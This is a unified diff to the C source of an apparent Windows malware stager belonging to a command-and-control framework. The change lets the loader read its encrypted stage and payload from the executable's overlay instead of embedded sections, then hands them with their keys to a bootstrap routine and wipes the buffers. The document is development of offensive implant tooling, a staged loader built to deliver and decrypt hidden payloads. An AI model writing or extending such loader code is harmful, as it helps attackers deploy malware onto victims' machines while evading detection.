@@ -30,6 +30,9 @@
 #include "bootstrap.h"
 #include "stage_data.h"
 #include "winapi.h"
+#ifndef STAGED_PAYLOAD_EMBEDDED
+#include "overlay_read.h"
+#endif
 #else
 #include <stddef.h>
 #include <wchar.h>
@@ -94,6 +97,20 @@ static int split_command_line(wchar_t *line, wchar_t **argv, int max) {
 #ifndef STAGER_UNIT_TEST
 int main(void) {
   wchar_t *line;
+  const unsigned char *stage = NULL;
+  size_t stage_len = 0;
+  const unsigned char *cipher = NULL;
+  size_t cipher_len = 0;
+#ifdef STAGED_PAYLOAD_EMBEDDED
+  stage = staged_loader_stage_start;
+  stage_len = (size_t)(staged_loader_stage_end - staged_loader_stage_start);
+  cipher = staged_loader_payload_start;
+  cipher_len =
+      (size_t)(staged_loader_payload_end - staged_loader_payload_start);
+#else
+  unsigned char *owned_stage = NULL;
+  unsigned char *owned_cipher = NULL;
+#endif
 
   if (c2_win_api_init() != 0 || wl_winapi_init() != 0)
     return 1;
@@ -109,16 +126,30 @@ int main(void) {
     return 1;
   }
 
+#ifndef STAGED_PAYLOAD_EMBEDDED
+  if (overlay_read_stage(&owned_stage, &stage_len) != 0) {
+    return 1;
+  }
+  if (overlay_read_payload(&owned_cipher, &cipher_len) != 0) {
+    SecureZeroMemory(owned_stage, stage_len);
+    c2_win_free(owned_stage);
+    return 1;
+  }
+  stage = owned_stage;
+  cipher = owned_cipher;
+#endif
   ret = staged_loader_bootstrap(
-      staged_loader_stage_start,
-      (size_t)(staged_loader_stage_end - staged_loader_stage_start),
-      staged_loader_stage_key_start,
+      stage, stage_len, staged_loader_stage_key_start,
       (size_t)(staged_loader_stage_key_end - staged_loader_stage_key_start),
-      staged_loader_payload_start,
-      (size_t)(staged_loader_payload_end - staged_loader_payload_start),
-      staged_loader_key_start,
+      cipher, cipher_len, staged_loader_key_start,
       (size_t)(staged_loader_key_end - staged_loader_key_start), argc,
       g_stager_argv);
+#ifndef STAGED_PAYLOAD_EMBEDDED
+  SecureZeroMemory(owned_cipher, cipher_len);
+  c2_win_free(owned_cipher);
+  SecureZeroMemory(owned_stage, stage_len);
+  c2_win_free(owned_stage);
+#endif
 
   return ret;
 }
